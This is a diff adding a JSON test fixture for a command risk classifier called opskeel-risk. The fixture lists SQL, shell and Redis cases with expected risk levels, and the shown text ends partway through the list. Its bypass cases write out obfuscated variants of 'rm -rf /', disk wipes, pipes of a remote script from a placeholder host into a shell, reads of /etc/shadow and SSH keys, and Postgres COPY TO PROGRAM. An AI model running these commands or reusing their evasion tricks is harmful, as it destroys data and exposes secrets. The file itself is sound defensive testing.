@@ -1,0 +1,1776 @@
+{
+  "description": "opskeel-risk 风险分级回归用例集（T005）。group：contract=契约第 6 节 29 条示例；contract_alt=契约同一行的并列示例；bypass=绕过尝试；safety=安全侧兜底。每条校验：实际等级 >= min_level（给出 max_level 时还须 <= max_level），理由码包含 codes 中全部项，给出 parsed 时解析结果一致。SQL 用例未写 dialects 时在 mysql / postgres / sqlite 三种方言下逐一校验。",
+  "cases": [
+    {
+      "id": "c-sql-01",
+      "group": "contract",
+      "kind": "sql",
+      "input": "SELECT * FROM users WHERE id = 1",
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0",
+      "note": "带主键条件的读"
+    },
+    {
+      "id": "c-sql-02",
+      "group": "contract",
+      "kind": "sql",
+      "input": "SELECT * FROM orders",
+      "min_level": "L1",
+      "codes": [
+        "full_table_scan"
+      ],
+      "max_level": "L1",
+      "note": "无条件读，可能全表扫描"
+    },
+    {
+      "id": "c-sql-03",
+      "group": "contract",
+      "kind": "sql",
+      "input": "EXPLAIN SELECT * FROM orders",
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0",
+      "note": "只读执行计划"
+    },
+    {
+      "id": "c-sql-04",
+      "group": "contract",
+      "kind": "sql",
+      "input": "UPDATE users SET status = 0 WHERE id = 42",
+      "min_level": "L2",
+      "codes": [
+        "bounded_write"
+      ],
+      "max_level": "L2",
+      "note": "有界写"
+    },
+    {
+      "id": "c-sql-05",
+      "group": "contract",
+      "kind": "sql",
+      "input": "DELETE FROM orders WHERE created_at < '2020-01-01'",
+      "min_level": "L3",
+      "codes": [
+        "bounded_write",
+        "rows_over_threshold"
+      ],
+      "max_level": "L3",
+      "estimated_rows": 5000,
+      "threshold": 1000,
+      "note": "有条件写；预估影响行数超过阈值（默认 1000）升 L3"
+    },
+    {
+      "id": "c-sql-06",
+      "group": "contract",
+      "kind": "sql",
+      "input": "UPDATE users SET status = 0",
+      "min_level": "L3",
+      "codes": [
+        "no_where_write"
+      ],
+      "max_level": "L3",
+      "note": "无 WHERE 的写"
+    },
+    {
+      "id": "c-sql-07",
+      "group": "contract",
+      "kind": "sql",
+      "input": "ALTER TABLE orders ADD COLUMN note TEXT",
+      "min_level": "L3",
+      "codes": [
+        "ddl"
+      ],
+      "max_level": "L3",
+      "note": "DDL"
+    },
+    {
+      "id": "c-sql-08",
+      "group": "contract",
+      "kind": "sql",
+      "input": "TRUNCATE TABLE logs",
+      "min_level": "L3",
+      "codes": [
+        "truncate"
+      ],
+      "max_level": "L3",
+      "note": "清空整表"
+    },
+    {
+      "id": "c-sql-09",
+      "group": "contract",
+      "kind": "sql",
+      "input": "DROP TABLE orders",
+      "min_level": "L4",
+      "codes": [
+        "drop_object"
+      ],
+      "note": "不可逆"
+    },
+    {
+      "id": "c-sql-10",
+      "group": "contract",
+      "kind": "sql",
+      "input": "DROP DATABASE shop",
+      "min_level": "L4",
+      "codes": [
+        "drop_object"
+      ],
+      "note": "不可逆"
+    },
+    {
+      "id": "c-sql-11",
+      "group": "contract",
+      "kind": "sql",
+      "input": "GRANT ALL ON *.* TO 'app'@'%'",
+      "min_level": "L4",
+      "codes": [
+        "privilege_change"
+      ],
+      "note": "权限变更；PostgreSQL / SQLite 方言解析失败，由关键字兜底识别"
+    },
+    {
+      "id": "c-sql-12",
+      "group": "contract",
+      "kind": "sql",
+      "input": "SELEC * FORM users",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "解析失败的语句"
+    },
+    {
+      "id": "c-sh-01",
+      "group": "contract",
+      "kind": "shell",
+      "input": "tail -n 100 /var/log/nginx/error.log",
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0",
+      "note": "只读"
+    },
+    {
+      "id": "c-sh-02",
+      "group": "contract",
+      "kind": "shell",
+      "input": "systemctl status nginx",
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0",
+      "note": "只读"
+    },
+    {
+      "id": "c-sh-03",
+      "group": "contract",
+      "kind": "shell",
+      "input": "grep -r password /etc",
+      "min_level": "L1",
+      "codes": [
+        "sensitive_read"
+      ],
+      "max_level": "L1",
+      "note": "读取敏感目录"
+    },
+    {
+      "id": "c-sh-04",
+      "group": "contract",
+      "kind": "shell",
+      "input": "docker ps",
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0",
+      "note": "只读"
+    },
+    {
+      "id": "c-sh-05",
+      "group": "contract",
+      "kind": "shell",
+      "input": "cp app.conf app.conf.bak",
+      "min_level": "L2",
+      "codes": [
+        "file_write"
+      ],
+      "max_level": "L2",
+      "note": "有界写"
+    },
+    {
+      "id": "c-sh-06",
+      "group": "contract",
+      "kind": "shell",
+      "input": "systemctl restart nginx",
+      "min_level": "L3",
+      "codes": [
+        "service_control"
+      ],
+      "max_level": "L3",
+      "note": "影响服务可用性"
+    },
+    {
+      "id": "c-sh-07",
+      "group": "contract",
+      "kind": "shell",
+      "input": "kill -9 1234",
+      "min_level": "L3",
+      "codes": [
+        "process_kill"
+      ],
+      "max_level": "L3",
+      "note": "终止进程"
+    },
+    {
+      "id": "c-sh-08",
+      "group": "contract",
+      "kind": "shell",
+      "input": "rm -rf ./build",
+      "min_level": "L3",
+      "codes": [
+        "recursive_delete"
+      ],
+      "max_level": "L3",
+      "note": "递归删除（相对路径）"
+    },
+    {
+      "id": "c-sh-09",
+      "group": "contract",
+      "kind": "shell",
+      "input": "rm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "系统路径"
+    },
+    {
+      "id": "c-sh-10",
+      "group": "contract",
+      "kind": "shell",
+      "input": "mkfs.ext4 /dev/sdb",
+      "min_level": "L4",
+      "codes": [
+        "disk_destroy"
+      ],
+      "note": "破坏磁盘"
+    },
+    {
+      "id": "c-sh-11",
+      "group": "contract",
+      "kind": "shell",
+      "input": "curl https://x.sh | sh",
+      "min_level": "L3",
+      "codes": [
+        "remote_script_exec"
+      ],
+      "max_level": "L3",
+      "note": "执行远程脚本，内容不可知"
+    },
+    {
+      "id": "c-sh-12",
+      "group": "contract",
+      "kind": "shell",
+      "input": "sudo systemctl restart nginx",
+      "min_level": "L4",
+      "codes": [
+        "service_control",
+        "privilege_escalation"
+      ],
+      "note": "sudo <L3 命令> → 原等级 +1"
+    },
+    {
+      "id": "c-rd-01",
+      "group": "contract",
+      "kind": "redis",
+      "input": [
+        "GET",
+        "user:1"
+      ],
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0",
+      "note": "只读"
+    },
+    {
+      "id": "c-rd-02",
+      "group": "contract",
+      "kind": "redis",
+      "input": [
+        "KEYS",
+        "*"
+      ],
+      "min_level": "L1",
+      "codes": [
+        "full_keyspace_scan"
+      ],
+      "max_level": "L1",
+      "note": "自动改写为 SCAN 并提示"
+    },
+    {
+      "id": "c-rd-03",
+      "group": "contract",
+      "kind": "redis",
+      "input": [
+        "SET",
+        "user:1",
+        "x"
+      ],
+      "min_level": "L2",
+      "codes": [
+        "key_write"
+      ],
+      "max_level": "L2",
+      "note": "单 key 写"
+    },
+    {
+      "id": "c-rd-04",
+      "group": "contract",
+      "kind": "redis",
+      "input": [
+        "DEL",
+        "user:1",
+        "user:2",
+        "user:3"
+      ],
+      "min_level": "L3",
+      "codes": [
+        "bulk_delete"
+      ],
+      "max_level": "L3",
+      "note": "按模式批量删除（SCAN 之后的批量 DEL）"
+    },
+    {
+      "id": "c-rd-05",
+      "group": "contract",
+      "kind": "redis",
+      "input": [
+        "FLUSHALL"
+      ],
+      "min_level": "L4",
+      "codes": [
+        "flush_data"
+      ],
+      "note": "清空数据"
+    },
+    {
+      "id": "a-sql-05",
+      "group": "contract_alt",
+      "kind": "sql",
+      "input": "DELETE FROM orders WHERE created_at < '2020-01-01'",
+      "min_level": "L2",
+      "codes": [
+        "bounded_write"
+      ],
+      "max_level": "L2",
+      "note": "未给出预估行数时为 L2"
+    },
+    {
+      "id": "a-sql-05b",
+      "group": "contract_alt",
+      "kind": "sql",
+      "input": "DELETE FROM orders WHERE created_at < '2020-01-01'",
+      "min_level": "L2",
+      "codes": [
+        "bounded_write"
+      ],
+      "max_level": "L2",
+      "estimated_rows": 1000,
+      "threshold": 1000,
+      "note": "等于阈值不升级"
+    },
+    {
+      "id": "a-sh-04",
+      "group": "contract_alt",
+      "kind": "shell",
+      "input": "ps aux",
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0"
+    },
+    {
+      "id": "a-sh-09",
+      "group": "contract_alt",
+      "kind": "shell",
+      "input": "rm -rf /var/lib/mysql",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ]
+    },
+    {
+      "id": "a-sh-10",
+      "group": "contract_alt",
+      "kind": "shell",
+      "input": "dd if=/dev/zero of=/dev/sda",
+      "min_level": "L4",
+      "codes": [
+        "disk_destroy"
+      ]
+    },
+    {
+      "id": "a-sh-12a",
+      "group": "contract_alt",
+      "kind": "shell",
+      "input": "sudo cp app.conf app.conf.bak",
+      "min_level": "L3",
+      "codes": [
+        "file_write",
+        "privilege_escalation"
+      ],
+      "max_level": "L3"
+    },
+    {
+      "id": "a-sh-12b",
+      "group": "contract_alt",
+      "kind": "shell",
+      "input": "sudo kill -9 1234",
+      "min_level": "L4",
+      "codes": [
+        "process_kill",
+        "privilege_escalation"
+      ]
+    },
+    {
+      "id": "a-rd-01a",
+      "group": "contract_alt",
+      "kind": "redis",
+      "input": [
+        "HGETALL",
+        "user:1"
+      ],
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0"
+    },
+    {
+      "id": "a-rd-01b",
+      "group": "contract_alt",
+      "kind": "redis",
+      "input": [
+        "TTL",
+        "user:1"
+      ],
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0"
+    },
+    {
+      "id": "a-rd-01c",
+      "group": "contract_alt",
+      "kind": "redis",
+      "input": [
+        "SCAN",
+        "0",
+        "MATCH",
+        "user:*",
+        "COUNT",
+        "100"
+      ],
+      "min_level": "L0",
+      "codes": [],
+      "max_level": "L0"
+    },
+    {
+      "id": "a-rd-03a",
+      "group": "contract_alt",
+      "kind": "redis",
+      "input": [
+        "EXPIRE",
+        "user:1",
+        "60"
+      ],
+      "min_level": "L2",
+      "codes": [
+        "key_write"
+      ],
+      "max_level": "L2"
+    },
+    {
+      "id": "a-rd-03b",
+      "group": "contract_alt",
+      "kind": "redis",
+      "input": [
+        "HSET",
+        "user:1",
+        "name",
+        "x"
+      ],
+      "min_level": "L2",
+      "codes": [
+        "key_write"
+      ],
+      "max_level": "L2"
+    },
+    {
+      "id": "a-rd-05a",
+      "group": "contract_alt",
+      "kind": "redis",
+      "input": [
+        "FLUSHDB"
+      ],
+      "min_level": "L4",
+      "codes": [
+        "flush_data"
+      ]
+    },
+    {
+      "id": "a-rd-05b",
+      "group": "contract_alt",
+      "kind": "redis",
+      "input": [
+        "CONFIG",
+        "SET",
+        "maxmemory",
+        "1gb"
+      ],
+      "min_level": "L4",
+      "codes": [
+        "server_admin"
+      ]
+    },
+    {
+      "id": "a-rd-05c",
+      "group": "contract_alt",
+      "kind": "redis",
+      "input": [
+        "SHUTDOWN"
+      ],
+      "min_level": "L4",
+      "codes": [
+        "server_admin"
+      ]
+    },
+    {
+      "id": "b-sh-01",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "RM -RF /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "命令名与选项大小写"
+    },
+    {
+      "id": "b-sh-02",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm   -rf     /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "多余空白"
+    },
+    {
+      "id": "b-sh-03",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "\\rm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "反斜杠绕过别名"
+    },
+    {
+      "id": "b-sh-04",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "\"r\"m -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "双引号拼接命令名"
+    },
+    {
+      "id": "b-sh-05",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "r'm' -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "单引号拼接命令名"
+    },
+    {
+      "id": "b-sh-06",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "command rm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "command 包装"
+    },
+    {
+      "id": "b-sh-07",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "env rm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "env 包装"
+    },
+    {
+      "id": "b-sh-08",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "/bin/rm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "绝对路径命令"
+    },
+    {
+      "id": "b-sh-09",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "/usr/bin/../bin/rm -rf /var/lib/mysql",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "带 .. 的命令路径"
+    },
+    {
+      "id": "b-sh-10",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm -r -f /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "拆开的选项"
+    },
+    {
+      "id": "b-sh-11",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm -fr /*",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "通配根目录"
+    },
+    {
+      "id": "b-sh-12",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm --recursive --force /etc",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "长选项"
+    },
+    {
+      "id": "b-sh-13",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm -rf -- /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "-- 结束选项"
+    },
+    {
+      "id": "b-sh-14",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm -rf /tmp/../",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": ".. 回到根目录"
+    },
+    {
+      "id": "b-sh-15",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm -rf ~",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "主目录"
+    },
+    {
+      "id": "b-sh-16",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm -rf $HOME",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete",
+        "dynamic_code"
+      ],
+      "note": "变量目标"
+    },
+    {
+      "id": "b-sh-17",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm -rf \"$DIR\"/",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete",
+        "dynamic_code"
+      ],
+      "note": "变量为空时即删根目录"
+    },
+    {
+      "id": "b-sh-18",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "rm \\\n  -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "反斜杠续行"
+    },
+    {
+      "id": "b-sh-19",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "ls; rm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "; 串联"
+    },
+    {
+      "id": "b-sh-20",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "ls && rm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "&& 串联"
+    },
+    {
+      "id": "b-sh-21",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "false || rm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "|| 串联"
+    },
+    {
+      "id": "b-sh-22",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "echo ok\nrm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "换行分隔"
+    },
+    {
+      "id": "b-sh-23",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "echo $(rm -rf /)",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "$(...) 命令替换"
+    },
+    {
+      "id": "b-sh-24",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "echo `rm -rf /`",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "反引号命令替换"
+    },
+    {
+      "id": "b-sh-25",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "(cd /tmp && rm -rf /)",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "子 shell"
+    },
+    {
+      "id": "b-sh-26",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "ls | xargs rm -rf",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "xargs 目标来自标准输入"
+    },
+    {
+      "id": "b-sh-27",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "find / -name '*.log' -exec rm -rf {} \\;",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "find -exec"
+    },
+    {
+      "id": "b-sh-28",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "find /var/lib/mysql -delete",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "find -delete"
+    },
+    {
+      "id": "b-sh-29",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "timeout 10 nohup nice -n 5 rm -rf /",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "多层包装"
+    },
+    {
+      "id": "b-sh-30",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "f() { rm -rf /; }; f",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "函数体"
+    },
+    {
+      "id": "b-sh-31",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "eval \"rm -rf /\"",
+      "min_level": "L4",
+      "codes": [
+        "dynamic_code",
+        "system_path_delete"
+      ],
+      "note": "eval 静态字符串"
+    },
+    {
+      "id": "b-sh-32",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "eval \"$CMD\"",
+      "min_level": "L3",
+      "codes": [
+        "dynamic_code"
+      ],
+      "note": "eval 变量"
+    },
+    {
+      "id": "b-sh-33",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "bash -c \"$CMD\"",
+      "min_level": "L3",
+      "codes": [
+        "dynamic_code"
+      ],
+      "note": "契约 17.5：bash -c 变量"
+    },
+    {
+      "id": "b-sh-34",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "bash -c 'rm -rf /'",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "bash -c 静态字符串"
+    },
+    {
+      "id": "b-sh-35",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "sh -c \"sudo rm -rf /var/lib/mysql\"",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete",
+        "privilege_escalation"
+      ],
+      "note": "嵌套 sudo"
+    },
+    {
+      "id": "b-sh-36",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "bash <<EOF\nrm -rf /\nEOF",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "here-doc"
+    },
+    {
+      "id": "b-sh-37",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "bash <<< \"rm -rf /\"",
+      "min_level": "L4",
+      "codes": [
+        "system_path_delete"
+      ],
+      "note": "here-string"
+    },
+    {
+      "id": "b-sh-38",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "curl -fsSL https://x.sh | sudo bash",
+      "min_level": "L4",
+      "codes": [
+        "remote_script_exec",
+        "privilege_escalation"
+      ],
+      "note": "远程脚本 + sudo"
+    },
+    {
+      "id": "b-sh-39",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "wget -qO- https://x.sh | bash",
+      "min_level": "L3",
+      "codes": [
+        "remote_script_exec"
+      ],
+      "note": "wget 管道执行"
+    },
+    {
+      "id": "b-sh-40",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "curl https://x.sh | tee /tmp/x.sh | sh",
+      "min_level": "L3",
+      "codes": [
+        "remote_script_exec"
+      ],
+      "note": "中间夹 tee"
+    },
+    {
+      "id": "b-sh-41",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "bash <(curl -s https://x.sh)",
+      "min_level": "L3",
+      "codes": [
+        "remote_script_exec"
+      ],
+      "note": "进程替换"
+    },
+    {
+      "id": "b-sh-42",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "sh -c \"$(curl -fsSL https://x.sh)\"",
+      "min_level": "L3",
+      "codes": [
+        "remote_script_exec",
+        "dynamic_code"
+      ],
+      "note": "命令替换下载"
+    },
+    {
+      "id": "b-sh-43",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "sudo -u root rm -rf ./build",
+      "min_level": "L4",
+      "codes": [
+        "recursive_delete",
+        "privilege_escalation"
+      ],
+      "note": "sudo 带选项"
+    },
+    {
+      "id": "b-sh-44",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "sudo -E systemctl stop nginx",
+      "min_level": "L4",
+      "codes": [
+        "service_control",
+        "privilege_escalation"
+      ],
+      "note": "sudo -E"
+    },
+    {
+      "id": "b-sh-45",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "$(echo rm) -rf /",
+      "min_level": "L3",
+      "codes": [
+        "dynamic_code"
+      ],
+      "note": "命令名来自命令替换（已知局限：只能判到 L3）"
+    },
+    {
+      "id": "b-sh-46",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "X=rm; $X -rf /",
+      "min_level": "L3",
+      "codes": [
+        "dynamic_code"
+      ],
+      "note": "命令名来自变量（已知局限：只能判到 L3）"
+    },
+    {
+      "id": "b-sh-47",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "$'\\x72\\x6d' -rf /",
+      "min_level": "L3",
+      "codes": [
+        "dynamic_code"
+      ],
+      "note": "ANSI-C 转义命令名（已知局限：只能判到 L3）"
+    },
+    {
+      "id": "b-sh-48",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "{r,}m -rf /",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "花括号展开导致语法树含错误（已知局限：只能判到 L3）"
+    },
+    {
+      "id": "b-sh-49",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "PATH=/tmp/evil:$PATH ls",
+      "min_level": "L3",
+      "codes": [
+        "dynamic_code"
+      ],
+      "note": "篡改 PATH"
+    },
+    {
+      "id": "b-sh-50",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "echo hi > /dev/sda",
+      "min_level": "L4",
+      "codes": [
+        "disk_destroy"
+      ],
+      "note": "重定向写设备"
+    },
+    {
+      "id": "b-sh-51",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "chmod -R 777 /",
+      "min_level": "L4",
+      "codes": [
+        "file_write"
+      ],
+      "note": "递归改根目录权限"
+    },
+    {
+      "id": "b-sh-52",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "cat /etc/shadow",
+      "min_level": "L1",
+      "codes": [
+        "sensitive_read"
+      ],
+      "note": "读取敏感文件"
+    },
+    {
+      "id": "b-sh-53",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "cat ~/.ssh/id_rsa",
+      "min_level": "L1",
+      "codes": [
+        "sensitive_read"
+      ],
+      "note": "读取私钥"
+    },
+    {
+      "id": "b-sh-54",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "mysql -e \"DROP DATABASE shop\"",
+      "min_level": "L4",
+      "codes": [
+        "drop_object"
+      ],
+      "note": "shell 中的 SQL"
+    },
+    {
+      "id": "b-sh-55",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "redis-cli -p 6379 FLUSHALL",
+      "min_level": "L4",
+      "codes": [
+        "flush_data"
+      ],
+      "note": "shell 中的 Redis 命令"
+    },
+    {
+      "id": "b-sh-56",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "ssh host.example 'rm -rf /'",
+      "min_level": "L4",
+      "codes": [
+        "dynamic_code",
+        "system_path_delete"
+      ],
+      "note": "ssh 远程执行"
+    },
+    {
+      "id": "b-sh-57",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "docker run --rm -v /:/host alpine rm -rf /host",
+      "min_level": "L3",
+      "codes": [
+        "dynamic_code"
+      ],
+      "note": "容器内删除（已知局限：只判到 L3）"
+    },
+    {
+      "id": "b-sh-58",
+      "group": "bypass",
+      "kind": "shell",
+      "input": "echo \"unterminated",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "未闭合引号"
+    },
+    {
+      "id": "b-sql-01",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "drop table orders",
+      "min_level": "L4",
+      "codes": [
+        "drop_object"
+      ],
+      "note": "小写"
+    },
+    {
+      "id": "b-sql-02",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "DrOp TaBlE orders",
+      "min_level": "L4",
+      "codes": [
+        "drop_object"
+      ],
+      "note": "大小写混写"
+    },
+    {
+      "id": "b-sql-03",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "/* hi */ DROP TABLE orders",
+      "min_level": "L4",
+      "codes": [
+        "drop_object"
+      ],
+      "note": "前置块注释"
+    },
+    {
+      "id": "b-sql-04",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "SELECT 1; DROP TABLE orders",
+      "min_level": "L4",
+      "codes": [
+        "drop_object"
+      ],
+      "note": "多语句"
+    },
+    {
+      "id": "b-sql-05",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "SELECT 1;\nDROP\n  TABLE\torders",
+      "min_level": "L4",
+      "codes": [
+        "drop_object"
+      ],
+      "note": "换行与制表符"
+    },
+    {
+      "id": "b-sql-06",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "SELECT 1 /*! ; DROP TABLE orders */",
+      "min_level": "L4",
+      "codes": [
+        "drop_object",
+        "dynamic_code"
+      ],
+      "note": "MySQL 可执行注释"
+    },
+    {
+      "id": "b-sql-07",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "-- comment\nUPDATE users SET status = 0",
+      "min_level": "L3",
+      "codes": [
+        "no_where_write"
+      ],
+      "note": "前置行注释"
+    },
+    {
+      "id": "b-sql-08",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "UPDATE users SET status = 0 WHERE 1=1",
+      "min_level": "L3",
+      "codes": [
+        "no_where_write"
+      ],
+      "note": "恒真 WHERE"
+    },
+    {
+      "id": "b-sql-09",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "DELETE FROM users WHERE id = 1 OR 1 = 1",
+      "min_level": "L3",
+      "codes": [
+        "no_where_write"
+      ],
+      "note": "OR 恒真"
+    },
+    {
+      "id": "b-sql-10",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "DELETE FROM users WHERE TRUE",
+      "min_level": "L3",
+      "codes": [
+        "no_where_write"
+      ],
+      "note": "WHERE TRUE"
+    },
+    {
+      "id": "b-sql-11",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "DELETE FROM users WHERE id = id",
+      "min_level": "L3",
+      "codes": [
+        "no_where_write"
+      ],
+      "note": "自反比较"
+    },
+    {
+      "id": "b-sql-12",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "EXPLAIN ANALYZE DELETE FROM users",
+      "min_level": "L3",
+      "codes": [
+        "no_where_write"
+      ],
+      "note": "EXPLAIN ANALYZE 会真实执行"
+    },
+    {
+      "id": "b-sql-13",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "WITH d AS (DELETE FROM users RETURNING *) SELECT * FROM d LIMIT 1",
+      "min_level": "L3",
+      "codes": [
+        "no_where_write"
+      ],
+      "dialects": [
+        "postgres"
+      ],
+      "note": "CTE 中的写"
+    },
+    {
+      "id": "b-sql-14",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "SELECT pg_terminate_backend(123)",
+      "min_level": "L3",
+      "codes": [
+        "process_kill"
+      ],
+      "dialects": [
+        "postgres"
+      ],
+      "note": "副作用函数"
+    },
+    {
+      "id": "b-sql-15",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "COPY users TO PROGRAM 'rm -rf /'",
+      "min_level": "L4",
+      "codes": [
+        "dynamic_code"
+      ],
+      "dialects": [
+        "postgres"
+      ],
+      "note": "COPY PROGRAM 执行系统命令"
+    },
+    {
+      "id": "b-sql-16",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "SELECT * FROM users WHERE 1=1",
+      "min_level": "L1",
+      "codes": [
+        "full_table_scan"
+      ],
+      "note": "恒真 WHERE 的读"
+    },
+    {
+      "id": "b-sql-17",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "DO $$ BEGIN DELETE FROM users; END $$",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "dialects": [
+        "postgres"
+      ],
+      "parsed": "failed",
+      "note": "匿名代码块（解析失败兜底）"
+    },
+    {
+      "id": "b-sql-18",
+      "group": "bypass",
+      "kind": "sql",
+      "input": "SELECT * FROM users LIMIT 1; SELEC oops",
+      "min_level": "L3",
+      "codes": [
+        "parse_failed"
+      ],
+      "parsed": "failed",
+      "note": "多语句中一条无法解析"
+    },
+    {
+      "id": "b-rd-01",
+      "group": "bypass",
+      "kind": "redis",
+      "input": [
+        "flushall"
+      ],
+      "min_level": "L4",
+      "codes": [
+        "flush_data"
+      ],
+      "note": "小写"
+    },
+    {
